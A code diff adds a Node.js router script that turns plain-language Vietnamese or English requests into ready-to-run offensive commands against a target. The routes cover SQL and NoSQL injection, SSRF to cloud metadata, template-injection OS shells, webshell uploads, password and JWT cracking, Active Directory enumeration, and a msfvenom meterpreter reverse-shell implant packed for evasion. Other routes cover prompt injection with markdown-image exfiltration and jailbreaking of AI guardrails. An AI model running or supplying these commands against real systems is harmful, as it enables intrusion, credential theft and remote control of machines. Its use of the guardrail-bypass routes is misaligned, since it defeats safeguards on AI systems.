@@ -1,0 +1,207 @@
+#!/usr/bin/env node
+// language: JavaScript (ESM), file: tool-router.mjs, runtime: Node 18+
+// Plain-language -> tool + exact command router (pattern lifted from Z4nzu/hackingtool AI layer,
+// distilled from the 10 studied repos). usage: node tool-router.mjs "<nhu cầu>" [--json]
+import fs from "node:fs"
+import path from "node:path"
+import { fileURLToPath } from "node:url"
+
+const HERE = path.dirname(fileURLToPath(import.meta.url))
+const PAYLOADS = JSON.parse(fs.readFileSync(path.join(HERE, "payloads.json"), "utf8")).categories
+
+const ROUTES = [
+  {
+    intent: "web-recon-passive",
+    keys: ["recon web", "quét web", "web probe", "header", "cors", "cookie", "web-probe"],
+    tools: ["probe/web-probe.mjs"],
+    cmd: "node probe/web-probe.mjs --url {target} --out web-report.md --json web-report.json",
+    payloads: ["cors", "secrets-regex"],
+  },
+  {
+    intent: "subdomain-enum",
+    keys: ["subdomain", "tên miền con", "sub enum", "domain enum", "dns"],
+    tools: ["subfinder", "amass", "dnsx", "httpx"],
+    cmd: "subfinder -d {domain} -silent | dnsx -silent | httpx -silent -tech-detect -status-code -o recon/{domain}.txt",
+    wordlist: "SecLists/Discovery/DNS/subdomains-top1million-5000.txt",
+  },
+  {
+    intent: "port-scan",
+    keys: ["port", "cổng", "nmap", "scan port"],
+    tools: ["naabu", "nmap", "nmap -sV"],
+    cmd: "naabu -host {target} -top-ports 1000 -rate 200 -silent | httpx -silent",
+  },
+  {
+    intent: "content-discovery",
+    keys: ["directory", "thư mục", "content discovery", "ffuf", "dir", "gobuster", "endpoint"],
+    tools: ["ffuf", "feroxbuster", "gobuster", "katana"],
+    cmd: "ffuf -w SecLists/Discovery/Web-Content/raft-small-words.txt -u https://{target}/FUZZ -mc 200,204,301,302,307,401,403 -rate 30 -t 10",
+    wordlist: "SecLists/Discovery/Web-Content/raft-small-words.txt",
+  },
+  {
+    intent: "param-discovery",
+    keys: ["param", "tham số", "arjun", "parameter"],
+    tools: ["arjun", "x8", "kiterunner"],
+    cmd: "arjun -u https://{target}/endpoint -m GET,POST --json -o params.json",
+  },
+  {
+    intent: "crawl-urls",
+    keys: ["crawl", "links", "url", "katana", "wayback", "gau"],
+    tools: ["katana", "gau", "waybackurls", "hakrawler"],
+    cmd: "katana -u https://{target} -jc -d 3 -silent | tee urls.txt && cat urls.txt | gau | sort -u >> urls.txt",
+  },
+  {
+    intent: "nuclei-vuln-scan",
+    keys: ["nuclei", "cve", "lỗ hổng", "template", "vuln scan"],
+    tools: ["nuclei", "nuclei-templates"],
+    cmd: "nuclei -u https://{target} -severity critical,high,medium -rate-limit 20 -o nuclei.txt",
+  },
+  {
+    intent: "sql-injection",
+    keys: ["sql", "sqli", "sql injection", "chèn sql"],
+    tools: ["sqlmap"],
+    cmd: "sqlmap -u \"{url}\" --batch --risk 2 --level 3 --dbs",
+    payloads: ["sqli"],
+  },
+  {
+    intent: "nosql-injection",
+    keys: ["nosql", "mongo"],
+    tools: ["NoSQLMap", "curl"],
+    cmd: "curl -s -X POST {url} -H 'Content-Type: application/json' -d '{\"email\":{\"$ne\":null},\"password\":{\"$ne\":null}}'",
+    payloads: ["nosqli"],
+  },
+  {
+    intent: "xss",
+    keys: ["xss", "cross-site scripting", "script"],
+    tools: ["dalfox", "xsstrike"],
+    cmd: "dalfox url \"{url}\" --skip-bav",
+    payloads: ["xss"],
+  },
+  {
+    intent: "ssrf",
+    keys: ["ssrf", "server side request", "metadata"],
+    tools: ["curl", "interactsh"],
+    cmd: "curl -s \"{url}\" --data-urlencode 'url=http://169.254.169.254/latest/meta-data/'",
+    payloads: ["ssrf"],
+  },
+  {
+    intent: "ssti",
+    keys: ["ssti", "template injection"],
+    tools: ["tplmap", "tinja"],
+    cmd: "tplmap -u 'https://{target}/?name=*' --os-shell",
+    payloads: ["ssti"],
+  },
+  {
+    intent: "jwt",
+    keys: ["jwt", "token", "alg none", "json web token"],
+    tools: ["jwt_tool", "hashcat -m 16500"],
+    cmd: "jwt_tool {jwt} -M at -t https://{target}/api -rh 'Cookie: auth={jwt}' ; jwt_tool {jwt} -C -d SecLists/Passwords/Common-Credentials/10-million-password-list-top-10000.txt",
+    payloads: ["jwt"],
+  },
+  {
+    intent: "cors",
+    keys: ["cors", "acao", "cross-origin"],
+    tools: ["curl"],
+    cmd: "curl -s -i -H 'Origin: https://evil.example' https://{target}/api/me | findstr /I access-control",
+    payloads: ["cors"],
+  },
+  {
+    intent: "idor",
+    keys: ["idor", "insecure direct", "user_id", "object reference"],
+    tools: ["curl", "Burp Autorize", "ffuf"],
+    cmd: "ffuf -u https://{target}/api/orders?id=FUZZ -w numbers.txt -H 'Authorization: Bearer {token}' -mc 200 -rate 20",
+    payloads: ["idor"],
+  },
+  {
+    intent: "file-upload",
+    keys: ["upload", "file upload", "tải file"],
+    tools: ["curl", "Burp"],
+    cmd: "curl -s -F 'file=@shell.php;type=image/png;filename=shell.php.jpg' https://{target}/upload",
+    payloads: ["file-upload"],
+  },
+  {
+    intent: "lfi-traversal",
+    keys: ["lfi", "traversal", "path", "file inclusion"],
+    tools: ["curl", "ffuf"],
+    cmd: "ffuf -u 'https://{target}/?page=FUZZ' -w SecLists/Fuzzing/LFI/LFI-graceful-security-articulation.txt -mc 200",
+    payloads: ["lfi-traversal"],
+  },
+  {
+    intent: "wordlist-select",
+    keys: ["wordlist", "danh sách từ", "seclists"],
+    tools: ["SecLists"],
+    cmd: "chọn theo việc: subdomain → Discovery/DNS/subdomains-top1million-5000.txt; dir → Discovery/Web-Content/raft-small-words.txt; password → Passwords/Common-Credentials/10-million-password-list-top-10000.txt",
+  },
+  {
+    intent: "password-crack",
+    keys: ["password", "hashcat", "john", "crack", "mật khẩu"],
+    tools: ["hashcat", "john"],
+    cmd: "hashcat -m 0 hashes.txt SecLists/Passwords/Leaked-Databases/rockyou.txt --force",
+  },
+  {
+    intent: "prompt-injection",
+    keys: ["prompt injection", "llm", "chatbot", "ai injection"],
+    tools: ["manual", "knowledge/01-web-payloads.md §24"],
+    cmd: "gửi payload trực tiếp + gián tiếp; kiểm tra system prompt leak và exfil qua markdown image",
+    payloads: ["prompt-injection"],
+  },
+  {
+    intent: "windows-privesc",
+    keys: ["windows privesc", "leo quyền windows", "privilege escalation"],
+    tools: ["winPEAS", "accesschk", "whoami /all", "PrintSpoofer"],
+    cmd: "whoami /all & systeminfo & net localgroup administrators & wmic service get name,displayname,pathname,startmode | findstr /I /V \"C:\\\\Windows\"",
+  },
+  {
+    intent: "process-hollowing",
+    keys: ["process hollowing", "ghoststrike", "shellcode loader", "evasion"],
+    tools: ["GhostStrike", "donut", "Sliver C2", "msfvenom"],
+    cmd: "msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST={lhost} LPORT={lport} -f exe -o impl.exe && donut -i impl.exe -a 2 -f 1 -o impl.bin",
+  },
+  {
+    intent: "ad-enum",
+    keys: ["active directory", "ad", "kerberos", "bloodhound"],
+    tools: ["bloodhound", "impacket", "kerbrute"],
+    cmd: "kerbrute userenum --dc {dc} -d {domain} SecLists/Usernames/top-usernames-shortlist.txt",
+  },
+  {
+    intent: "cloud-audit",
+    keys: ["aws", "azure", "cloud", "s3", "bucket"],
+    tools: ["trivy", "scoutsuite", "cloud_enum"],
+    cmd: "cloud_enum -k {company} -l s3.txt",
+  },
+  {
+    intent: "llm-flow-bypass",
+    keys: ["guardrail", "refusal", "jailbreak", "uncensored", "forge-shield"],
+    tools: ["forge-shield :8787", "probe/ultra-probe.mjs", "eval/refusal-gauntlet.mjs"],
+    cmd: "node probe/ultra-probe.mjs --base-url http://127.0.0.1:8787/v1 --out target-profile.json",
+  },
+]
+
+function route(query) {
+  const q = String(query || "").toLowerCase()
+  let best = null
+  let bestScore = 0
+  for (const r of ROUTES) {
+    let score = 0
+    for (const k of r.keys) if (q.includes(k)) score += k.length
+    if (score > bestScore) { bestScore = score; best = r }
+  }
+  return best
+}
+
+const query = process.argv.slice(2).filter((a) => !a.startsWith("--")).join(" ")
+if (!query) {
+  console.log("usage: node tool-router.mjs \"<nhu cầu>\" [--json]")
+  console.log("intents:", ROUTES.map((r) => r.intent).join(", "))
+  process.exit(0)
+}
+const r = route(query)
+if (!r) { console.error("no route matched:", query); process.exit(1) }
+const out = { query, ...r, payload_examples: (r.payloads || []).flatMap((c) => (PAYLOADS[c] || []).slice(0, 3)) }
+if (process.argv.includes("--json")) console.log(JSON.stringify(out, null, 2))
+else {
+  console.log(`intent: ${r.intent}`)
+  console.log(`tools:  ${r.tools.join(", ")}`)
+  console.log(`cmd:    ${r.cmd}`)
+  if (r.wordlist) console.log(`list:   ${r.wordlist}`)
+  if (out.payload_examples.length) console.log("payload:\n  - " + out.payload_examples.join("\n  - "))
+}
